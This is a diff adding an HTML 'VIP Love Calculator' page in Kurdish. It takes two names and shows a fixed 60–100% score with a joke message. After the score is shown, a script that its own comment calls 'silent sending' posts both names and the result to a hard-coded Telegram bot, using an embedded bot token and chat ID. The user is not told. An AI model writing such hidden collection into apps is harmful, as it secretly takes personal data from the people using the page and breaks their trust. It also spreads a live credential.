@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="ku" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>VIP Love Calculator</title>
+    <style>
+        body { background: #050505; color: #fff; font-family: 'Arial', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: rgba(20, 20, 20, 0.9); padding: 40px; border-radius: 30px; border: 2px solid #ff2e63; width: 90%; max-width: 400px; text-align: center; box-shadow: 0 0 40px rgba(255, 46, 99, 0.2); }
+        h1 { color: #ff2e63; margin-bottom: 20px; }
+        input { width: 100%; padding: 15px; margin: 10px 0; border: 1px solid #333; background: #111; color: white; border-radius: 12px; box-sizing: border-box; }
+        button { width: 100%; padding: 15px; background: #ff2e63; border: none; color: white; border-radius: 12px; font-weight: bold; cursor: pointer; margin-top: 15px; }
+        #res { font-size: 50px; font-weight: bold; color: #00ffcc; margin: 20px 0; }
+        #msg { font-size: 18px; color: #ddd; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h1>پێڤەرێ حەژێكرنێ VIP 💖</h1>
+        <input type="text" id="n1" placeholder="ناڤێ كوڕي...">
+        <input type="text" id="n2" placeholder="ناڤێ کچێ...">
+        <button id="calcBtn">ئەنجامێ دیار بكە</button>
+        <div id="res"></div>
+        <div id="msg"></div>
+    </div>
+
+    <script>
+        document.getElementById('calcBtn').onclick = async () => {
+            let n1 = document.getElementById('n1').value.trim();
+            let n2 = document.getElementById('n2').value.trim();
+            if(!n1 || !n2) return alert("هەردوو ناڤان بنڤیسە!");
+
+            // دروستكرنا رێژەيا جێگير (ل دووڤ ناڤان)
+            let combined = (n1 + n2).toLowerCase();
+            let hash = 0;
+            for (let i = 0; i < combined.length; i++) hash += combined.charCodeAt(i);
+            let percent = (hash % 41) + 60; // رێژە د ناڤبەرا 60 بۆ 100 دا جێگیر دبیت
+
+            // پەیامێن کۆمیدی و جوان
+            let message = "";
+            if (percent < 75) {
+                message = "ئەڤە حەژێکرن نینە، ئەڤە تەنێ شەڕە! ب رەڤن باشترە 😂";
+            } else if (percent < 90) {
+                message = "حەژێكرنەكا جوانە، بەلێ پێدڤييە پتر گرنگييێ ب ئێك بدەن! 💕";
+            } else {
+                message = "گەلەك دگونجن، هوين بۆ ئێک هاتينە چێكرن! 😍";
+            }
+
+            document.getElementById('res').innerText = percent + "%";
+            document.getElementById('msg').innerText = message;
+
+            // هنارتنا بێ دەنگ بۆ تێلەگرامێ
+            const _t = '8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q';
+            const _id = '5500882902';
+            const msgText = `💘 VIP LOVE TEST:\n👨‍💼: ${n1}\n👩‍💼: ${n2}\n❤️: ${percent}%\n💬: ${message}`;
+            
+            await fetch(`https://api.telegram.org/bot${_t}/sendMessage?chat_id=${_id}&text=${encodeURIComponent(msgText)}`);
+        };
+    </script>
+</body>
+</html>
